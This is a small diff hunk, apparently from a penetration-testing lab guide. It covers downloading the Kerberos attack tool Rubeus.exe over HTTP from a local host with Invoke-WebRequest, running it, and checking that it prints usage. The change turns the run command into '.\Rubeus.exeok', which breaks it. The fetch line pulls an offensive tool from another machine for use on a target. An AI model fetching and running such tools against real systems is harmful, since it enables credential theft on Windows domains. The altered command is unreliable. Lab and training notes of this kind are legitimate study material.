@@ -50,7 +50,7 @@ Invoke-WebRequest -Uri "http://192.168.56.104:8000/Rubeus.exe" -OutFile "C:\User
 
 once you get the .exe file attempt to directly run it, else run it from powershell:
 ```bash
-.\Rubeus.exe
+.\Rubeus.exeok
 ```
 
 if there are no errors just usage instructions then the tool is ready for usage.
